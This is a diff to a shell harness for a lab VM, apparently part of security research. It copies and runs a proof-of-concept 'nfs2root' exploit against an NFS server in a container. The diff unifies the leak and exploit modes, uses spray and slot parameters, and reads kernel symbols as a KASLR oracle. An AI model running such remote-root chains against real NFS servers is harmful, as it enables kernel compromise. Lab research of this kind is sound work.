@@ -161,9 +161,11 @@ copy_guest_files() {
 }
 
 copy_pocs() {
-	ssh_vm "mkdir -p $RUN_DIR/temp"
-	scp_vm "$REPO_DIR/nfs2root_poc.py" "$REPO_DIR/nfs2root_final.py" \
-		"$SSH_USER@127.0.0.1:$RUN_DIR/"
+	ssh_vm "mkdir -p $RUN_DIR/temp $RUN_DIR/experiments"
+	scp_vm "$REPO_DIR/nfs2root.py" "$SSH_USER@127.0.0.1:$RUN_DIR/"
+	# the unified entrypoint delegates the endgame to tf2_endgame2.py and its
+	# sibling modules; ship the whole python set (small, no data files)
+	scp_vm $REPO_DIR/experiments/*.py "$SSH_USER@127.0.0.1:$RUN_DIR/experiments/"
 }
 
 provision() {
@@ -263,18 +265,18 @@ cmd_run() {
 	log "NFS service reachable at $CT_IP:2049"
 
 	if [ "$mode" = final ]; then
-		log "running nfs2root_final.py (NFS-only chain)"
+		log "running nfs2root.py exploit (NFS-only remote chain)"
 		if [ -n "$envs" ]; then
-			ssh_vm "cd $RUN_DIR && sudo -n env$envs python3 ./nfs2root_final.py $CT_IP 2049 $*"
+			ssh_vm "cd $RUN_DIR && sudo -n env$envs python3 ./nfs2root.py $CT_IP 2049 exploit $*"
 		else
-			ssh_vm "cd $RUN_DIR && sudo -n python3 ./nfs2root_final.py $CT_IP 2049 $*"
+			ssh_vm "cd $RUN_DIR && sudo -n python3 ./nfs2root.py $CT_IP 2049 exploit $*"
 		fi
 	else
 		local ig
 		ig=0x$(read_sym init_groups)
 		log "oracle (VM /proc/kallsyms): init_groups=$ig"
-		ssh_vm "cd $RUN_DIR && sudo -n python3 ./nfs2root_poc.py $CT_IP 2049 \
-			--leak --spray 8 --slots 32 --init-groups $ig $*"
+		ssh_vm "cd $RUN_DIR && sudo -n python3 ./nfs2root.py $CT_IP 2049 leak \
+			--spray 8 --slots 32 --init-groups $ig $*"
 	fi
 
 	echo
@@ -338,9 +340,10 @@ usage: ./lab/lab.sh <command>
 
   up                    download, provision and start the VM + nfsd container
   run [--final] [args]  reset the VM, then run the PoC inside it against
-                       10.0.3.50:2049. default: nfs2root_poc.py --leak
-                       --spray 8 with the oracle (init_groups from
-                       /proc/kallsyms). KEEP=1 skips the reset.
+                       10.0.3.50:2049. default: nfs2root.py leak --spray 8
+                       with the oracle (init_groups from /proc/kallsyms).
+                       --final runs the remote-only endgame. KEEP=1 skips
+                       the reset.
   reset                 hard-reset the VM (clean kernel after a trigger)
   oracle                print the KASLR slide seen on the VM
   status                VM, container and nfsd state
